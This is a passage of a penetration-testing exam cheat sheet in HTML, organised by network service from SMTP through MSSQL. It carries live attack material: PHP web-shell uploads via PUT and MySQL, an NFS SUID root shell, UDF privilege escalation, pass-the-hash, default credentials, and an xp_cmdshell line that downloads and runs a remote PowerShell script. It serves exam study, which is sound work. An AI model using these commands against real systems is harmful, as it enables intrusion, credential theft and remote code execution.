+<p>Primary: <a data-pre-exam-only href="https://www.qualys.com/regresshion-cve-2024-6387" target="_blank" rel="noopener noreferrer">https://www.qualys.com/regresshion-cve-2024-6387 ↗</a></p>
+</details>
+<details id="ref-4-3-smtp-port-25-465-587">
+<summary>📧 4.3 SMTP --- Port 25 / 465 / 587</summary>
+<p><code>[PORT:25] [PORT:465] [PORT:587] [SERVICE:SMTP]</code></p>
+<pre class="ref-code"><code class="language-bash"># ── FINGERPRINT ──
+nc -nv $IP 25
+nmap -sV --script smtp-commands,smtp-open-relay,smtp-vuln-cve2010-4344 -p 25 $IP
+
+# ── USER ENUMERATION ──
+smtp-user-enum -M VRFY -U /usr/share/seclists/Usernames/Names/names.txt -t $IP
+smtp-user-enum -M EXPN -U users.txt -t $IP
+smtp-user-enum -M RCPT -U users.txt -t $IP -D $DOMAIN
+
+# Manual:
+nc -nv $IP 25
+EHLO test
+VRFY root   # often disabled — a 252/502 answer proves nothing about the user; RCPT below is the reliable test
+VRFY admin
+VRFY www-data
+EXPN root       # Expand alias — often disabled, same caveat as VRFY
+RCPT TO:&lt;root@$DOMAIN&gt;    # Full address — a bare username gets 501/550 even if the user exists
+
+# ── RELAY / RECIPIENT CAPABILITY CHECK — NO MESSAGE DELIVERY ──
+# Stop at RCPT: learn whether the server accepts the envelope without sending content.
+swaks --server "$IP" --from "probe@${DOMAIN:-example.com}" --to "probe@${DOMAIN:-example.com}" --quit-after RCPT   # use a domain from a banner/cert if $DOMAIN is empty — probe@ alone is rejected before RCPT
+
+# ── RELAY TEST ──
+nmap --script smtp-open-relay $IP -p25
+# If relay is open, record the capability. Use it only when it directly supports an in-scope objective and the current exam rules permit the exact action.
+</code></pre>
+</details>
+<details id="ref-4-4-dns-port-53">
+<summary>🌐 4.4 DNS --- Port 53</summary>
+<p><code>[PORT:53] [SERVICE:DNS]</code></p>
+<pre class="ref-code"><code class="language-bash"># ── BASIC QUERIES ──
+dig @$IP domain.com
+for t in A MX TXT NS SOA; do dig @$IP domain.com $t; done   # ANY is refused/blocked on most servers and deprecated — a refused ANY proves nothing
+nslookup domain.com $IP
+
+# ── ZONE TRANSFER (massive info dump — try ALWAYS) ──
+dig axfr @$IP domain.com
+# Zone = the domain from the cert/banner (the SOA answer's 1st field is the NS name, not the zone) — do not derive it from dig SOA.
+# dnsrecon:
+dnsrecon -d domain.com -t axfr -n $IP
+# If zone transfer works — add ALL discovered hosts to /etc/hosts
+
+# ── REVERSE DNS ──
+dig -x $IP @$IP
+nmap -R -sL $SCOPE_CIDR    # Reverse lookup the exact in-scope CIDR only (SCOPE_CIDR defined in §2.1 from the Exam Control Panel — never guess a CIDR)
+
+# ── SUBDOMAIN BRUTE FORCE ──
+dnsrecon -d domain.com -D /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt -t brt -n $IP
+gobuster dns -d domain.com -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt -r $IP:53
+fierce --domain domain.com --dns-servers $IP
+amass enum -d domain.com -r $IP
+
+# ── DNSSEC ──
+dig @$IP domain.com DNSKEY
+dig @$IP domain.com DS
+
+# ── TIPS ──
+# DNS on TCP = zone transfer
+# DNS on UDP = normal queries
+# If port 53 TCP open → zone transfer likely possible
+# Always try: dig axfr — worst case is REFUSED
+# Discovered hosts → add to /etc/hosts → re-run web enum
+</code></pre>
+</details>
+<details id="ref-4-5-http-https-ports-80-443-8080-8443-8000-8888">
+<summary>🌍 4.5 HTTP / HTTPS --- Ports 80, 443, 8080, 8443, 8000, 8888</summary>
+<p><code>[WEB:ENUM] [PORT:80] [PORT:443] [VHOST]</code></p>
+<p><strong>Run Nikto after confirming each HTTP/HTTPS service.</strong> Do this for the actual scheme, port, and virtual host (not blindly against every open port). It is a noisy scanner; validate every finding manually. Use separate scan files per target/port.</p>
+<pre class="ref-code"><code class="language-bash">
+# __ Nginx _________________
+https://github.com/DepthFirstDisclosures/Nginx-Rift
+
+# ── INITIAL FINGERPRINT: SET THE REAL CONFIRMED WEB URL ──
+mkdir -p scans/web
+WEB_URL="http://$IP:80"    # Set the confirmed scheme, port, and vhost for THIS web service
+whatweb "$WEB_URL" -a 3
+curl -I "$WEB_URL"         # Headers (Server, X-Powered-By, etc.)
+curl -sL "$WEB_URL" | head -100
+
+# ── NIKTO: RUN ON EACH CONFIRMED HTTP(S) SERVICE ──
+nikto -h "$WEB_URL" -output scans/web/nikto-80.txt -Format txt
+# HTTPS example (save separately):
+# For HTTPS, set WEB_URL="https://$IP:443" (or the confirmed HTTPS vhost), then run:
+# nikto -h "$WEB_URL" -output scans/web/nikto-443.txt -Format txt
+# Set WEB_URL to a hostname if virtual-host routing requires it.
+
+# ── CONTENT DISCOVERY COMBO (run as needed) ──
+# Gobuster — fast, reliable
+# try /usr/share/seclists/Discovery/Web-Content/directory-list-2.3-medium.txt if you get nothing from raft
+gobuster dir -u "$WEB_URL" \
+  -w /usr/share/seclists/Discovery/Web-Content/raft-medium-directories.txt \
+  -x php,html,txt,asp,aspx,jsp,py,rb,bak,old,zip,gz,sql,json,xml,config \
+  -t 50 -o scans/web/gobuster.txt
+
+# Feroxbuster — recursive (finds /admin/login, /api/v1/users etc.)
+feroxbuster -u "$WEB_URL" \
+  -w /usr/share/seclists/Discovery/Web-Content/raft-medium-directories.txt \
+  -x php,html,txt,asp,aspx -t 50 --depth 3 -o scans/web/ferox.txt
+
+# FFUF — best for parameter fuzzing
+# Baseline first: measure the 404 size, then filter on it (else every wordlist entry is a "hit"):
+BASE404=$(curl -so /dev/null -w '%{size_download}' "$WEB_URL/does-not-exist-12345"); CODE404=$(curl -so /dev/null -w '%{http_code}' "$WEB_URL/does-not-exist-12345")   # if CODE404 is 200 (SPA/custom 404 page), do NOT use -fs on size — it filters every real page; use -fw/-fl or manual review
+ffuf -u "$WEB_URL/FUZZ" \
+  -w /usr/share/seclists/Discovery/Web-Content/common.txt \
+  -mc 200,301,302,401,403 -fs "$BASE404" \
+  -o scans/web/ffuf.txt -of md
+
+# Nikto ran above; review its findings alongside manual web checks.
+
+# ── MANUAL CHECKS (do these by hand!) ──
+# Essential paths to always check:
+curl -s "$WEB_URL/robots.txt"
+curl -s "$WEB_URL/sitemap.xml"
+curl -s "$WEB_URL/.git/HEAD"            # Exposed git repo! — see 03 §6.1A before downloading source
+curl -s "$WEB_URL/.git/config"   # same rule — 03 §6.1A
+# Rule note: do not reconstruct/download exposed source locally unless it is necessary
+# to compromise this target; delete the local copy after the objective.
+curl -s "$WEB_URL/.env"                 # Environment vars
+curl -s "$WEB_URL/config.php"
+curl -s "$WEB_URL/phpinfo.php"          # PHP configuration / environment disclosure (read-only — do not save a copy; see the phpinfo checklist below)
+
+# ── IF PHPINFO IS EXPOSED: READ THIS CHECKLIST ──
+# VERSION / BUILD
+# [ ] PHP version: search exact version + OS/package revision for CVEs.
+# [ ] Server API: Apache module, CGI/FastCGI, etc. (changes execution context).
+# [ ] Build date, compiler, OS and architecture (32/64-bit).
+# [ ] Confirm vendor/distro backports before treating a version as vulnerable.
+#
+# DANGEROUS / INTERESTING CONFIGURATION
+# [ ] disable_functions: note whether exec, shell_exec, system, passthru,
+#     proc_open, popen, etc. are disabled. Empty does NOT prove RCE;
+#     you still need an executable primitive such as a command injection,
+#     vulnerable upload, or suitable file inclusion.
+# [ ] allow_url_include: On may enable remote URL inclusion in a compatible
+#     include() path. allow_url_fopen: On alone does NOT make LFI become RFI.
+# [ ] open_basedir: note allowed filesystem paths; empty/unset means no
+#     open_basedir restriction (other OS permissions still apply).
+# [ ] display_errors: On may disclose filesystem paths, stack traces and
+#     application internals. expose_php: On may disclose PHP in headers.
+# [ ] register_globals / magic_quotes_gpc: legacy settings (removed in PHP
+#     5.4); relevant only on very old runtimes, not modern PHP.
+#
+# PATHS / FILESYSTEM / INCLUDE CONTEXT
+# [ ] DOCUMENT_ROOT, SCRIPT_FILENAME, PATH_TRANSLATED.
+# [ ] upload_tmp_dir, session.save_path and whether those locations are
+#     writable by the web-server user (do not assume they are).
+# [ ] extension_dir and every custom include_path entry.
+# [ ] Compare discovered paths with LFI parameters and upload locations.
+#
+# MODULES / LIBRARY VERSIONS
+# [ ] Note loaded extensions: mysqli, pdo_mysql, curl, gd, ldap, etc.
+# [ ] Check cURL and OpenSSL sections for linked library versions.
+# [ ] Use exact runtime + linked-library versions for CVE research.
+#
+# ENVIRONMENT / SERVER / SESSION
+# [ ] Inspect Environment and _SERVER values for usernames, hostnames,
+#     internal paths, virtual hosts and interesting HTTP_* values.
+# [ ] Note SERVER_SOFTWARE, HTTP_HOST, DOCUMENT_ROOT and SCRIPT_NAME.
+# [ ] Check session.save_path permissions and session configuration.
+# [ ] session.upload_progress may create temporary session data; it is
+#     NOT an RCE by itself. Consider it only with a proven LFI/read primitive,
+#     writable session storage and a target-specific race/poisoning condition.
+#
+# FOLLOW-UP DECISION PATH
+# [ ] Correlate phpinfo paths/settings with a confirmed LFI, upload or
+#     application include mechanism; test one evidence-backed path at a time.
+# [ ] If PHP version is old, verify exact CVE prerequisites and patch status
+#     before attempting a PoC. Searchsploit can help locate references:
+#       searchsploit php <version>
+# [ ] Treat phpinfo as sensitive information disclosure. Do not leave a
+#     copy or exposed test page behind; report/remove only as authorized.
+# QUICK PRIORITY: PHP version + disable_functions + DOCUMENT_ROOT +
+# upload_tmp_dir + session.save_path + allow_url_include.
+curl -s "$WEB_URL/wp-config.php"
+curl -s "$WEB_URL/web.config"
+curl -s "$WEB_URL/.htaccess"
+curl -s "$WEB_URL/backup.zip"
+curl -s "$WEB_URL/admin/"
+curl -s "$WEB_URL/api/"
+curl -s "$WEB_URL/swagger.json"         # API docs
+curl -s "$WEB_URL/api/swagger.json"
+curl -s "$WEB_URL/server-status"        # Apache status
+
+# ── VHOST / SUBDOMAIN DISCOVERY ──
+# If domain name is known:
+gobuster vhost -u "$WEB_URL" -d "$DOMAIN" -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt --append-domain
+BASE=$(curl -so /dev/null -w '%{size_download}' "$WEB_URL/")
+test -n "$BASE" || echo "WARNING: baseline empty (host down / wrong vhost?) — fix the URL before fuzzing"
+ffuf -u "$WEB_URL/" -H "Host: FUZZ.$DOMAIN" \
+  -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt \
+  -fs "$BASE"    # Filter by default response size (if the baseline is 0, -fs 0 filters nothing — re-check the URL)
+
+# ── HTTPS SPECIFIC ──
+# Check certificate for hostnames/emails
+openssl s_client -connect $IP:443 -servername "$DOMAIN" &lt;/dev/null 2&gt;/dev/null | openssl x509 -noout -text | grep -E "DNS:|Subject:"   # -servername: without SNI you read the default vhost's cert
+# SSL vulnerabilities
+nmap --script ssl-enum-ciphers,ssl-heartbleed,ssl-poodle -p 443 $IP
+# sslscan / testssl.sh are NOT on stock Kali — install pre-exam, or use the nmap ssl-enum-ciphers line above:
+#   sudo apt install sslscan
+#   git clone https://github.com/drwetter/testssl.sh.git   # then ./testssl.sh/testssl.sh $IP
+sslscan $IP:443
+testssl.sh $IP
+
+# ── PARAMETER FUZZING ──
+# Find hidden parameters on a page
+BASE_PARAM=$(curl -so /dev/null -w '%{size_download}' "$WEB_URL/page.php")
+test -n "$BASE_PARAM" || echo "WARNING: baseline empty — fix the URL before fuzzing"
+ffuf -u "$WEB_URL/page.php?FUZZ=test" \
+  -w /usr/share/seclists/Discovery/Web-Content/burp-parameter-names.txt \
+  -fs "$BASE_PARAM"
+
+# ── HTTP METHODS ──
+curl -X OPTIONS "$WEB_URL/" -v
+# If PUT allowed:
+curl -X PUT "$WEB_URL/shell.php" -d "&lt;?php system(\$_GET['cmd']); ?&gt;"
+# If TRACE allowed → Cross-Site Tracing possible
+
+# ── DEFAULT CREDENTIALS TABLE ──
+# Always check these on every web app:
+# Tomcat:        admin:admin | tomcat:tomcat | admin:tomcat | tomcat:s3cr3t | admin:s3cr3t | admin:password | tomcat:password | admin:manager   # canonical list — same in 03 §6.10
+# Jenkins:       admin:admin | admin:(blank)
+# phpMyAdmin:    root:(blank) | root:root | root:toor
+# Nagios:        nagiosadmin:nagios
+# Grafana:       admin:admin
+# Kibana:        elastic:changeme
+# Splunk:        admin:changeme
+# WebLogic:      weblogic:weblogic | weblogic:welcome1
+# JBoss:         admin:admin
+# Glassfish:     admin:adminadmin
+# Roundcube:     admin:admin
+# Zabbix:        Admin:zabbix
+# Cacti:         admin:admin
+# OpenVPN AS:    admin:admin
+# Plex:          admin:admin
+# Netdata:       (no auth by default)
+# Home Assistant:(no pass by default)
+
+# ── TECHNOLOGY-SPECIFIC PATHS ──
+# WordPress:  /wp-login.php /wp-admin /wp-json/wp/v2/users /xmlrpc.php
+# Drupal:     /user/login /node/add /admin/config
+# Joomla:     /administrator /configuration.php.bak
+# WordPress / Joomla / Drupal: PHP2Shell 2026 concerns the PHP RUNTIME,
+# not a CMS version. See section 6.9A for required LFI/session/deserialization gates.
+# Laravel:    /.env /storage/logs/laravel.log
+# Rails:      /rails/info/properties /rails/info/routes
+# Django:     /admin /static/admin
+# Node/Express: /api/ /__express/ 
+# Spring:     /actuator /actuator/env /actuator/heapdump /h2-console
+# Struts:     *.action *.do
+</code></pre>
+</details>
+<details id="ref-4-6-smb-ports-139-445">
+<summary>🖥️ 4.6 SMB --- Ports 139, 445</summary>
+<p><code>[PORT:445] [PORT:139] [SERVICE:SMB]</code></p>
+<pre class="ref-code"><code class="language-bash"># ── FINGERPRINT ──
+nmap -sV -p139,445 $IP
+nmap --script smb-os-discovery,smb-security-mode,smb2-security-mode -p445 $IP
+nxc smb $IP   # Shows OS, hostname, domain, SMB signing status
+
+# ── NULL SESSION / ANONYMOUS ──
+smbclient -L //$IP -N                     # List shares (no auth)
+smbmap -H $IP                             # Map shares
+# Null form: -N (smbclient) = -u '' -p '' (nxc/smbmap) — if one form fails, try the other before concluding anonymous is disabled
+smbmap -H $IP -u '' -p ''                 # Explicit null
+smbmap -H $IP -u 'guest' -p ''
+nxc smb $IP --shares -u '' -p ''
+nxc smb $IP --shares -u 'guest' -p ''
+
+# ── CONNECT TO SHARES ──
+smbclient //$IP/SHARE -N
+smbclient "//$IP/SHARE" -U "user"           # password prompt
+smbclient "//$IP/SHARE" -U "domain\\user"   # password prompt
+# Inside smbclient — enumerate remotely before retrieving anything:
+smb: \&gt; ls              # List current directory
+smb: \&gt; recurse ON      # Make subsequent ls recursive (listing only)
+smb: \&gt; ls              # Inspect names/paths without bulk retrieval
+smb: \&gt; get NECESSARY_FILE   # ONLY if this exact file is necessary to compromise the target
+smb: \&gt; put shell.asp   # Upload only when justified by your attack path
+
+# Non-interactive recursive LISTING (no bulk mget):
+smbclient //$IP/SHARE -N -c 'recurse;ls'
+# If one exact remote artifact is necessary, retrieve only that path and delete
+# the local copy after the objective. Do not mirror/mget an entire share.
+
+# ── FULL ENUMERATION ──
+mkdir -p scans/smb   # required: tee/-oA fail without this directory
+# Default: enum4linux-ng only (the legacy enum4linux -a run below is a fallback — do not run both back-to-back).
+enum4linux-ng $IP -A -oA scans/smb/enum4linux-ng 2&gt;/dev/null
+# Fallback only if enum4linux-ng is unavailable:
+# enum4linux -a $IP 2&gt;/dev/null | tee scans/smb/enum4linux.txt
+
+# nxc full sweep
+nxc smb $IP -u "$AUTH_USER" -p "$AUTH_PASS" --shares
+nxc smb $IP -u "$AUTH_USER" -p "$AUTH_PASS" --sessions
+nxc smb $IP -u "$AUTH_USER" -p "$AUTH_PASS" --users
+nxc smb $IP -u "$AUTH_USER" -p "$AUTH_PASS" --groups
+nxc smb $IP -u "$AUTH_USER" -p "$AUTH_PASS" --computers
+nxc smb $IP -u "$AUTH_USER" -p "$AUTH_PASS" --loggedon-users
+nxc smb $IP -u "$AUTH_USER" -p "$AUTH_PASS" --disks
+nxc smb $IP -u '' -p '' --rid-brute
+
+
+# ── VULNERABILITY CHECKS ──
+nmap -Pn -n -p445 --script smb-protocols,smb2-security-mode,smb2-time,smb-os-discovery $IP
+# Then run ONE exact smb-vuln-* check only when SMB/OS evidence justifies that specific hypothesis.
+
+# EternalBlue (MS17-010) manual check:
+python3 checker.py $IP    # From exploit repo
+
+# ── PASS THE HASH VIA SMB ──
+nxc smb $IP -u user -H NTLMHASH
+nxc smb $IP -u Administrator -H HASH --sam
+smbclient //$IP/SHARE -U user --pw-nt-hash NTLMHASH
+
+# ── TIPS ──
+# Always look for:
+#   - passwords in .txt .doc .xlsx .conf files
+#   - scripts that run as another user (check scheduled tasks)
+#   - writable shares → upload shell → find execution vector
+#   - .ini files (autorun.ini can execute on connect)
+#   - Sysvol/NETLOGON → Group Policy → GPP passwords (cpassword)
+# GPP password decrypt:
+gpp-decrypt "ENCRYPTEDPASSWORD"
+# Or: smbclient "//$DC/SYSVOL" -U "$DOMAIN/$AUTH_USER" -c 'recurse; ls Policies/*/MACHINE/Preferences/Groups/Groups.xml'   # or nxc … -M gpp_password (see 09 §19.3)
+</code></pre>
+</details>
+<details id="ref-4-7-ldap-ports-389-636-3268-3269">
+<summary>📒 4.7 LDAP --- Ports 389, 636, 3268, 3269</summary>
+<p><code>[AD:LDAP] [PORT:389] [PORT:636]</code></p>
+<pre class="ref-code"><code class="language-bash"># ── ANONYMOUS BIND ──
+mkdir -p scans/ldap   # required: the anon_dump.txt redirect below fails without it
+# Derive the real base DN from $DOMAIN (e.g. domain.local -&gt; dc=domain,dc=local):
+BASE_DN=$(echo "$DOMAIN" | awk -F. '{for(i=1;i&lt;=NF;i++) printf "%sdc=%s", (i&gt;1?",":""), $i}')   # or: ldapsearch -b "" -s base namingContexts
+ldapsearch -x -H ldap://$IP -b "" -s base
+ldapsearch -x -H ldap://$IP -b "$BASE_DN"
+ldapsearch -x -H ldap://$IP -b "$BASE_DN" "(objectClass=*)" &gt; scans/ldap/anon_dump.txt
+
+# ── AUTHENTICATED ──
+ldapsearch -x -H ldap://$IP -D "$AUTH_USER@$DOMAIN" -W -b "$BASE_DN"   # AD form first
+# OpenLDAP only (not AD): -D "cn=$AUTH_USER,$BASE_DN"
+ldapsearch -x -H ldap://$IP -D "domain\\user" -W -b "$BASE_DN" "(objectClass=user)"
+
+# ── USEFUL LDAP QUERIES ──
+# All users:
+ldapsearch -x -H ldap://$IP -b "$BASE_DN" "(objectClass=user)" sAMAccountName
+# All computers:
+ldapsearch -x -H ldap://$IP -b "$BASE_DN" "(objectClass=computer)" name
+# All groups:
+ldapsearch -x -H ldap://$IP -b "$BASE_DN" "(objectClass=group)" name cn
+# Admin users:
+ldapsearch -x -H ldap://$IP -b "$BASE_DN" "(adminCount=1)" sAMAccountName
+# Password policy:
+ldapsearch -x -H ldap://$IP -b "$BASE_DN" "(objectClass=domain)" pwdProperties
+# Users with SPN (Kerberoastable):
+ldapsearch -x -H ldap://$IP -b "$BASE_DN" "(servicePrincipalName=*)" sAMAccountName servicePrincipalName
+# AS-REP Roastable (no preauth):
+ldapsearch -x -H ldap://$IP -b "$BASE_DN" "(userAccountControl:1.2.840.113556.1.4.803:=4194304)" sAMAccountName
+# Descriptions (often contain passwords!):
+ldapsearch -x -H ldap://$IP -b "$BASE_DN" "(objectClass=user)" description sAMAccountName | grep -A1 "description:"
+
+# ── LDAPDOMAINDUMP ──
+ldapdomaindump -u "$DOMAIN\$AUTH_USER" -p "$AUTH_PASS" $IP -o loot/ldap/
+# Creates HTML/JSON/grep-able files of all objects
+
+# ── TIPS ──
+# Port 3268 = Global Catalog (LDAP) — often more data
+# Port 3269 = Global Catalog over SSL
+# Always check description field — admins leave passwords here
+# Check for "password" in any attribute:
+ldapsearch -x -H ldap://$IP -b "$BASE_DN" "(objectClass=user)" | grep -i pass
+</code></pre>
+</details>
+<details id="ref-4-8-nfs-port-2049">
+<summary>📂 4.8 NFS --- Port 2049</summary>
+<p><code>[LINUX:NFS] [PORT:2049]</code></p>
+<pre class="ref-code"><code class="language-bash"># ── ENUMERATION ──
+showmount -e $IP
+nmap --script nfs-ls,nfs-showmount,nfs-statfs -p2049 $IP
+rpcinfo -p $IP | grep nfs
+
+# ── MOUNT ──
+sudo mkdir -p /mnt/nfs
+sudo mount -t nfs "$IP:&lt;export-from-showmount&gt;" /mnt/nfs -o nolock   # replace &lt;export&gt; with the real export from showmount -e above — /share is a placeholder
+sudo mount -t nfs4 "$IP:&lt;export-from-showmount&gt;" /mnt/nfs   # NFSv4
+ls -la /mnt/nfs                     # Check permissions
+
+# ── NO_ROOT_SQUASH EXPLOIT ──
+# Check /etc/exports — ONLY after you have a shell on the target (this file lives on the TARGET, not Kali):
+cat /etc/exports     # Look for no_root_squash — without a shell, infer no_root_squash from mount behaviour instead
+# If present:
+cp /bin/bash /mnt/nfs/bash
+chmod +s /mnt/nfs/bash   # Set SUID
+# On target — path INSIDE the export (e.g. /share/bash), NOT Kali's /mnt/nfs:
+&lt;export-path-on-target&gt;/bash -p   # Gives root
+
+# Alternative — create SUID shell:
+# On attacker:
+cat &gt; /tmp/suid.c &lt;&lt; 'EOF'
+#include &lt;stdio.h&gt;
+#include &lt;stdlib.h&gt;
+int main() { setuid(0); setgid(0); system("/bin/bash"); return 0; }
+EOF
+gcc /tmp/suid.c -o /mnt/nfs/suid
+chmod +s /mnt/nfs/suid
+# On target: /tmp/suid
+
+# ── UID IMPERSONATION ──
+# If files owned by UID 1001 and you can't read them:
+# Create user with same UID on your Kali:
+useradd -u 1001 tempuser
+su tempuser
+cat /mnt/nfs/sensitive_file
+</code></pre>
+</details>
+<details id="ref-4-9-rpc-ports-111-135">
+<summary>🔌 4.9 RPC --- Ports 111, 135</summary>
+<p><code>[PORT:111] [PORT:135] [SERVICE:RPC]</code></p>
+<pre class="ref-code"><code class="language-bash"># ── RPCBIND (111) ──
+rpcinfo -p $IP
+nmap --script rpcinfo -p111 $IP
+
+# ── RPCCLIENT (135) ──
+rpcclient -U "" -N $IP         # Null session
+# Gate: modern Windows (RestrictAnonymous=1, default since Server 2003 SP1) blocks anonymous
+# SAM enumeration — if the null session fails, re-run with the authenticated form below
+# before concluding "no users exist".
+rpcclient -U "$AUTH_USER" "$IP"  # password prompt
+
+# Useful rpcclient commands:
+rpcclient&gt; srvinfo               # Server info
+rpcclient&gt; enumdomains           # List domains
+rpcclient&gt; querydominfo          # Domain info
+rpcclient&gt; enumdomusers          # List users
+rpcclient&gt; enumdomgroups         # List groups
+rpcclient&gt; queryuser 0x1f4       # User details (RID in hex)
+rpcclient&gt; getdompwinfo          # Password policy
+rpcclient&gt; enumalsgroups domain  # Alias groups
+rpcclient&gt; lookupnames user      # Get SID for user
+rpcclient&gt; lookupsids S-1-5-21-&lt;a&gt;-&lt;b&gt;-&lt;c&gt;-1000   # Get username for SID — domain SID from querydominfo / enumdomusers above, not a literal xxx
+
+# ── RID CYCLING (enumerate users) ──
+# Default: nxc --rid-brute (one session, seconds) — use this first:
+nxc smb $IP -u '' -p '' --rid-brute
+# Fallback only (slow: ~700 sequential rpcclient invocations, ~1s each = 10+ min, no progress output):
+# for i in $(seq 500 1200); do
+#   rpcclient -U "" -N $IP -c "queryuser $(printf '0x%x' $i)" 2&gt;/dev/null | grep -i "user name"
+# done
+
+
+# ── MSRPC SPECIFIC ATTACKS ──
+# PrintNightmare check:
+nmap --script msrpc-enum $IP
+impacket-rpcdump $IP | grep -i print
+</code></pre>
+</details>
+<details id="ref-4-10-snmp-port-161-udp">
+<summary>📡 4.10 SNMP --- Port 161 UDP</summary>
+<p><code>[PORT:161] [SERVICE:SNMP]</code></p>
+<pre class="ref-code"><code class="language-bash"># ── COMMUNITY STRING BRUTEFORCE ──
+onesixtyone -c /usr/share/seclists/Discovery/SNMP/common-snmp-community-strings.txt $IP
+onesixtyone -c /usr/share/wordlists/metasploit/snmp_default_pass.txt $IP
+# Or with nmap:
+nmap -sU -p161 --script snmp-brute $IP
+
+# ── SNMPWALK (dump everything) ──
+mkdir -p scans/snmp   # required: the redirects below fail without it
+# Use the community string found by the brute-force above (default shown is "public"):
+COMMUNITY=public
+snmpwalk -c "$COMMUNITY" -v1 $IP &gt; scans/snmp/full.txt 2&gt;/dev/null
+snmpwalk -c "$COMMUNITY" -v2c $IP &gt; scans/snmp/full_v2.txt 2&gt;/dev/null
+
+# ── TARGETED OID QUERIES ──
+# Running processes (GOLD MINE — reveals service names/paths/args):
+snmpwalk -c "$COMMUNITY" -v1 $IP 1.3.6.1.2.1.25.4.2.1.2
+# Process command lines (even better — may show passwords in args!):
+snmpwalk -c "$COMMUNITY" -v1 $IP 1.3.6.1.2.1.25.4.2.1.5
+# Installed software:
+snmpwalk -c "$COMMUNITY" -v1 $IP 1.3.6.1.2.1.25.6.3.1.2
+# Network interfaces:
+snmpwalk -c "$COMMUNITY" -v1 $IP 1.3.6.1.2.1.2.2.1
+# Open TCP ports:
+snmpwalk -c "$COMMUNITY" -v1 $IP 1.3.6.1.2.1.6.13.1.3
+# User accounts:
+snmpwalk -c "$COMMUNITY" -v1 $IP 1.3.6.1.4.1.77.1.2.25
+# System info:
+snmpwalk -c "$COMMUNITY" -v1 $IP 1.3.6.1.2.1.1
+
+# ── SNMP-CHECK ──
+snmp-check $IP -c "$COMMUNITY" -v 1   # NOT on stock Kali — if "command not found", use snmpwalk 1.3.6.1.2.1.1 (above) instead
+snmp-check $IP -c "$COMMUNITY" -v 2c
+
+# ── SNMPSET (write, if writable community) ──
+snmpset -c private -v1 $IP 1.3.6.1.2.1.1.6.0 s "pwned"
+
+# ── SNMP TO SHELL (if Net-SNMP with extend) ──
+# If extend functionality enabled:
+snmpwalk -c "$COMMUNITY" -v2c $IP NET-SNMP-EXTEND-MIB::nsExtendOutputFull
+
+# ── TIPS ──
+# Process args often leak: passwords, connection strings, API keys
+# Windows SNMP leaks usernames, shares, services, software list
+# SNMPv3 auth — replace with the discovered SNMPv3 user/credentials (discover first: snmpwalk -v3 -l noAuthNoPriv -u &lt;user&gt; $IP):
+snmpwalk -v3 -l authPriv -u $SNMP_USER -a SHA -A $SNMP_AUTH -x AES -X $SNMP_PRIV $IP
+</code></pre>
+</details>
+<details id="ref-4-11-mysql-port-3306">
+<summary>🗄️ 4.11 MySQL --- Port 3306</summary>
+<p><code>[PORT:3306] [SERVICE:MYSQL]</code></p>
+<pre class="ref-code"><code class="language-bash"># ── CONNECT ──
+mysql -h $IP -u root -p
+mysql -h $IP -u root --password=''
+mysql -h $IP -u root --password=root
+mysql -h $IP -u '' --password=''     # Anonymous
+
+# ── ENUMERATION ──
+SHOW databases;
+USE mysql;
+SHOW tables;
+SELECT * FROM user;                  # Username + password hashes
+SELECT user, host, authentication_string FROM mysql.user;
+SELECT @@hostname, @@datadir, @@version, @@global.secure_file_priv;
+SHOW variables LIKE 'secure_file_priv';  # Empty = no directory restriction; still needs FILE privilege (SHOW GRANTS) + a writable path
+
+# ── FILE READ ──
+SELECT LOAD_FILE('/etc/passwd');
+SELECT LOAD_FILE('/root/.ssh/id_rsa');
+SELECT LOAD_FILE('/var/www/html/config.php');
+
+# ── FILE WRITE → WEBSHELL ──
+SELECT "&lt;?php system($_GET['cmd']); ?&gt;" INTO OUTFILE '/var/www/html/shell.php';
+SELECT "&lt;?php system($_GET['cmd']); ?&gt;" INTO DUMPFILE '/var/www/html/shell.php';
+-- Need: FILE privilege + secure_file_priv = '' + write access to path
+
+# ── UDF PRIVILEGE ESCALATION ──
+# STAGE the .so first — the block below fails with NULL if /tmp/raptor_udf2.so was never transferred:
+#   1) On Kali: searchsploit -m &lt;raptor_udf2.c EDB id&gt; &amp;&amp; gcc -shared -o raptor_udf2.so raptor_udf2.c -fPIC
+#   2) Transfer raptor_udf2.so to /tmp/ on the target (see §15 transfer methods).
+#   3) Check plugin_dir first, and that it is writable:
+SELECT @@global.plugin_dir;   # run FIRST — /usr/lib/mysql/plugin (Debian), /usr/lib64/mysql/plugin (RHEL), /usr/lib/mariadb/plugin (MariaDB)
+# If running as root + plugin_dir writable:
+use mysql;
+create table foo(line blob);
+insert into foo values(load_file('/tmp/raptor_udf2.so'));
+select * from foo into dumpfile '&lt;plugin_dir-from-above&gt;/raptor_udf2.so';
+create function do_system returns integer soname 'raptor_udf2.so';
+select do_system('id &gt; /tmp/out; chown user /tmp/out');
+
+# ── ONLINE GUESSING — LAST RESORT ──
+# Confirm scope + lockout policy; use only a small, evidence-derived shortlist.
+SHORTLIST=notes/password-shortlist.txt
+test -s "$SHORTLIST" &amp;&amp; hydra -l root -P "$SHORTLIST" $IP mysql -t 2
+
+# ── NMAP SCRIPTS ──
+nmap --script mysql-info,mysql-databases,mysql-users,mysql-empty-password -p3306 $IP
+</code></pre>
+</details>
+<details id="ref-4-12-mssql-port-1433">
+<summary>🗄️ 4.12 MSSQL --- Port 1433</summary>
+<p><code>[PORT:1433] [SERVICE:MSSQL]</code></p>
+<pre class="ref-code"><code class="language-bash"># ── CONNECT ──
+impacket-mssqlclient domain/user@$IP
+impacket-mssqlclient user@$IP -windows-auth     # Windows auth
+impacket-mssqlclient user@$IP -port 1433
+
+# ── ENUMERATION ──
+SELECT @@version;
+SELECT name FROM sys.databases;
+SELECT name FROM sys.tables;
+SELECT name FROM master.dbo.sysdatabases;
+SELECT srvname, isremote FROM sysservers;     # Linked servers!
+SELECT * FROM fn_my_permissions(NULL, 'SERVER');
+EXEC xp_msver;                                # Server info
+
+# ── XP_CMDSHELL → RCE ──
+-- Enable (need sysadmin):
+EXEC sp_configure 'show advanced options', 1; RECONFIGURE;
+EXEC sp_configure 'xp_cmdshell', 1; RECONFIGURE;
+EXEC xp_cmdshell 'whoami';
+# Pre-flight: echo $LHOST — the URL below must contain your real Kali IP, not the literal word LHOST.
+EXEC xp_cmdshell 'powershell -c "IEX(New-Object Net.WebClient).DownloadString(''http://$LHOST/shell.ps1'')"';
+
+-- If can't enable directly:
